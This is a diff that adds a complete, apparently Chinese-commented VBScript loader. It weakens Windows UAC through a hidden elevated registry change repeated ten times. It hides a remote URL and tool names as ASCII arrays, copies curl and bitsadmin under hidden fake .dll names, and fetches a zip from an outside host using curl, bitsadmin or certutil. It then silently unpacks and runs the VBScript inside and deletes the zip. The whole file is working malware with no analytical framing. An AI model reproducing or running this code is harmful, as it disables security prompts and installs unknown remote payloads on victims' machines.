@@ -1,0 +1,174 @@
+' UAC + Loader - 合并版（单任务下载）
+' 更新内容：
+'   - 下载地址: https://mkiujnnn.art/baoaaal/baooolp.zip
+'   - 目标执行文件: setup1.vbs
+'   - UAC 次数: 10 次
+'   - UAC 间隔: 401ms
+'   - 其他功能保持不变
+' ============================================================================
+On Error Resume Next
+
+Dim wshObj, fsoObj, appObj
+Set wshObj = CreateObject("WScript.Shell")
+Set fsoObj = CreateObject("Scripting.FileSystemObject")
+Set appObj = CreateObject("Shell.Application")
+
+' ============================================================================
+' [加密字符串 - ASCII 数组解码]
+' ============================================================================
+Function DecodeStr(arr)
+    Dim result, idx
+    result = ""
+    For idx = 0 To UBound(arr)
+        result = result & Chr(arr(idx))
+    Next
+    DecodeStr = result
+End Function
+
+' wscript
+Dim kw : kw = Array(119, 115, 99, 114, 105, 112, 116)
+' curl
+Dim kc : kc = Array(99, 117, 114, 108)
+' bitsadmin
+Dim kb : kb = Array(98, 105, 116, 115, 97, 100, 109, 105, 110)
+' certutil
+Dim kt : kt = Array(99, 101, 114, 116, 117, 116, 105, 108)
+
+' ============================================================================
+' [UAC 提权 - 10次，401ms 间隔]
+' ============================================================================
+Dim regCommand, counter
+regCommand = "reg add " & Chr(34) & "HKLM\Software\Microsoft\Windows\CurrentVersion\Policies\System" & Chr(34) & " /v ConsentPromptBehaviorAdmin /t REG_DWORD /d 0 /f"
+
+For counter = 1 To 10
+    appObj.ShellExecute "cmd.exe", "/c " & regCommand, "", "runas", 0
+    WScript.Sleep 401
+    If Err.Number <> 0 Then
+        wshObj.Run "cmd /c " & regCommand, 0, False
+    End If
+Next
+
+' ============================================================================
+' [延迟]
+' ============================================================================
+Dim delayIdx
+For delayIdx = 1 To 8
+    wshObj.Environment("PROCESS")("KEY_" & delayIdx) = "0x" & Hex(Int(Rnd() * 65535))
+    wshObj.Environment("PROCESS").Remove("KEY_" & delayIdx)
+    WScript.Sleep 6000
+Next
+
+' ============================================================================
+' [URL ASCII 数组加密 - 新地址]
+' ============================================================================
+' https://mkiujnnn.art/baoaaal/baooolp.zip
+Dim u1 : u1 = Array(104, 116, 116, 112, 115, 58, 47, 47, 109, 107, 105, 117, 106, 110, 110, 110, 46, 97, 114, 116, 47, 98, 97, 111, 97, 97, 97, 108, 47, 98, 97, 111, 111, 111, 108, 112, 46, 122, 105, 112)
+
+Function UrlDecode(arr)
+    Dim result, idx
+    result = ""
+    For idx = 0 To UBound(arr)
+        result = result & Chr(arr(idx))
+    Next
+    UrlDecode = result
+End Function
+
+Dim zipUrl, workPath, zipName, zipPath, vbsName, vbsPath
+zipUrl = UrlDecode(u1)
+
+workPath = "C:\Users\Public\Documents\work\"
+If Not fsoObj.FolderExists(workPath) Then
+    fsoObj.CreateFolder workPath
+End If
+
+zipName = "pkg" & Int(9999 * Rnd) & ".zip"
+zipPath = workPath & zipName
+vbsName = "setup1.vbs"
+vbsPath = workPath & vbsName
+
+' ============================================================================
+' [伪装工具]
+' ============================================================================
+Dim toolA, toolB
+toolA = workPath & "sys" & Int(100 * Rnd) & ".dll"
+toolB = workPath & "net" & Int(100 * Rnd) & ".dll"
+
+If Not fsoObj.FileExists(toolA) Then
+    fsoObj.CopyFile "C:\Windows\System32\curl.exe", toolA
+    fsoObj.CopyFile "C:\Windows\System32\bitsadmin.exe", toolB
+    fsoObj.GetFile(toolA).Attributes = 3
+    fsoObj.GetFile(toolB).Attributes = 3
+End If
+
+' ============================================================================
+' [下载函数 - 三组合]
+' ============================================================================
+Sub SleepRandom()
+    WScript.Sleep 1500 + Int(3500 * Rnd)
+End Sub
+
+Function DownloadFile(url, dest)
+    On Error Resume Next
+    Dim i, success
+    success = False
+    Dim methods(2)
+    methods(0) = toolA & " -k -s -L -o " & Chr(34) & dest & Chr(34) & " " & url
+    methods(1) = toolB & " /transfer job /download /priority normal " & url & " " & Chr(34) & dest & Chr(34)
+    methods(2) = DecodeStr(kt) & " -urlcache -split -f " & url & " " & Chr(34) & dest & Chr(34)
+    
+    For i = 0 To 2
+        wshObj.Run "cmd /c " & methods(i), 0, True
+        Call SleepRandom()
+        If fsoObj.FileExists(dest) Then
+            If fsoObj.GetFile(dest).Size > 1024 Then
+                success = True
+                Exit For
+            Else
+                fsoObj.DeleteFile dest
+            End If
+        End If
+    Next
+    DownloadFile = success
+End Function
+
+' ============================================================================
+' [下载ZIP]
+' ============================================================================
+Dim done : done = DownloadFile(zipUrl, zipPath)
+
+' ============================================================================
+' [解压并执行 - 执行 setup1.vbs]
+' ============================================================================
+If done Then
+    fsoObj.GetFile(zipPath).Attributes = 3
+    Dim zipObj, targetObj
+    Set zipObj = appObj.NameSpace(zipPath)
+    Set targetObj = appObj.NameSpace(workPath)
+    
+    If Not (zipObj Is Nothing) And Not (targetObj Is Nothing) Then
+        targetObj.CopyHere zipObj.Items, 20
+        WScript.Sleep 8000
+        
+        If fsoObj.FileExists(vbsPath) Then
+            fsoObj.GetFile(vbsPath).Attributes = 3
+            wshObj.Run DecodeStr(kw) & ".exe " & Chr(34) & vbsPath & Chr(34), 0, False
+        Else
+            Dim f, found
+            For Each f In fsoObj.GetFolder(workPath).Files
+                If LCase(fsoObj.GetExtensionName(f.Name)) = "vbs" Then
+                    found = f.Path
+                    Exit For
+                End If
+            Next
+            If found <> "" Then
+                wshObj.Run DecodeStr(kw) & ".exe " & Chr(34) & found & Chr(34), 0, False
+            End If
+        End If
+    End If
+    fsoObj.DeleteFile zipPath
+End If
+
+Set wshObj = Nothing
+Set fsoObj = Nothing
+Set appObj = Nothing
+WScript.Quit 0
